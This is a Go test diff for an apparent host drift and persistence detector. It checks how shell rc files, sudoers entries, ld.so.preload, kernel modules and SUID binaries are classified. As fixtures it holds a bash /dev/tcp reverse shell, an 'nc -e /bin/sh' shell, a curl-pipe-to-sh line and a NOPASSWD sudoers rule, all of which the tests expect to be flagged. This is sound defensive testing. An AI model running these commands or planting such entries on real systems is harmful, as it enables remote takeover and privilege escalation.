@@ -249,6 +249,17 @@ func TestLowRisk(t *testing.T) {
 		{"wants link", Item{Kind: KindUnit, Data: m("path", "/etc/systemd/system/multi-user.target.wants/nginx.service", "exec_start", "/usr/sbin/nginx")}, true},
 		{"wants with local program", Item{Kind: KindUnit, Data: m("path", "/etc/systemd/system/multi-user.target.wants/x.service", "exec_start", "/opt/x/run")}, false},
 		{"packaged unit from tmp", Item{Kind: KindUnit, Data: m("path", "/lib/systemd/system/x.service", "exec_start", "-/tmp/x")}, false},
+		{"stock bashrc", Item{Kind: KindFile, Data: m("path", "/home/nick/.bashrc", "content", "eval \"$(dircolors -b)\"\nalias ls='ls --color=auto'")}, true},
+		{"bashrc reverse shell", Item{Kind: KindFile, Data: m("path", "/root/.bashrc", "content", "bash -i >& /dev/tcp/1.2.3.4/4444 0>&1")}, false},
+		{"bashrc curl pipe", Item{Kind: KindFile, Data: m("path", "/etc/profile.d/x.sh", "content", "curl -s http://e/x | sh")}, false},
+		{"stock sudoers", Item{Kind: KindFile, Data: m("path", "/etc/sudoers", "content", "%sudo ALL=(ALL:ALL) ALL")}, true},
+		{"nopasswd sudoers", Item{Kind: KindFile, Data: m("path", "/etc/sudoers.d/90-x", "content", "nick ALL=(ALL) NOPASSWD:ALL")}, false},
+		{"empty preload", Item{Kind: KindFile, Data: m("path", "/etc/ld.so.preload", "size", "0")}, true},
+		{"preload entry", Item{Kind: KindFile, Data: m("path", "/etc/ld.so.preload", "size", "20", "content", "/lib/x.so")}, false},
+		{"module", Item{Kind: KindModule, Data: m("name", "virtio_net")}, true},
+		{"out-of-tree module", Item{Kind: KindModule, Data: m("name", "x", "taint", "OE")}, false},
+		{"system suid", Item{Kind: KindSUID, Data: m("path", "/usr/bin/sudo")}, true},
+		{"opt suid", Item{Kind: KindSUID, Data: m("path", "/opt/x/helper")}, false},
 		{"alias to packaged unit", Item{Kind: KindUnit, Data: m("path", "/etc/systemd/system/syslog.service", "link", "/usr/lib/systemd/system/rsyslog.service", "exec_start", "/usr/sbin/rsyslogd -n")}, true},
 		{"masked unit", Item{Kind: KindUnit, Data: m("path", "/etc/systemd/system/x.service", "link", "/dev/null")}, true},
 		{"link to admin file", Item{Kind: KindUnit, Data: m("path", "/etc/systemd/system/x.service", "link", "/opt/x/x.service", "exec_start", "/opt/x/run")}, false},
@@ -269,5 +280,35 @@ func TestLowRisk(t *testing.T) {
 		if got := LowRisk(c.it); got != c.want {
 			t.Errorf("%s: LowRisk = %v, want %v", c.name, got, c.want)
 		}
+	}
+}
+
+func TestDriftForNewKinds(t *testing.T) {
+	file := func(path, content string) Item {
+		return Item{Kind: KindFile, Key: path, Data: map[string]string{"path": path, "sha256": "aa", "content": content}}
+	}
+	for _, tc := range []struct {
+		it      Item
+		id      string
+		sev     checks.Severity
+		noDrift bool
+	}{
+		{it: file("/etc/sudoers.d/x", "x ALL=(ALL) NOPASSWD:ALL"), id: "A2", sev: checks.High},
+		{it: file("/home/a/.bashrc", "alias ll='ls -l'"), id: "S4", sev: checks.Medium},
+		{it: file("/root/.bashrc", "nc -e /bin/sh 1.2.3.4 4444"), id: "S4", sev: checks.High},
+		{it: file("/etc/ld.so.preload", "/lib/x.so"), noDrift: true},
+		{it: Item{Kind: KindModule, Key: "m", Data: map[string]string{"name": "m", "taint": "OE"}}, id: "S6", sev: checks.High},
+		{it: Item{Kind: KindSUID, Key: "/usr/bin/x", Data: map[string]string{"path": "/usr/bin/x"}}, id: "A3", sev: checks.High},
+		{it: Item{Kind: KindSUID, Key: "/tmp/x", Data: map[string]string{"path": "/tmp/x"}}, noDrift: true},
+	} {
+		f, ok := DriftFinding(tc.it, nil)
+		if ok == tc.noDrift || (ok && (f.CheckID != tc.id || f.Severity != tc.sev)) {
+			t.Errorf("%s: ok=%v %+v", tc.it.Data["path"]+tc.it.Data["name"], ok, f)
+		}
+	}
+	old := file("/home/a/.bashrc", "")
+	old.Data["sha256"] = "bb"
+	if f, _ := DriftFinding(file("/home/a/.bashrc", "x"), &old); !strings.HasPrefix(f.Title, "Changed") || f.Evidence["previous_sha256"] != "bb" {
+		t.Errorf("changed file = %+v", f)
 	}
 }
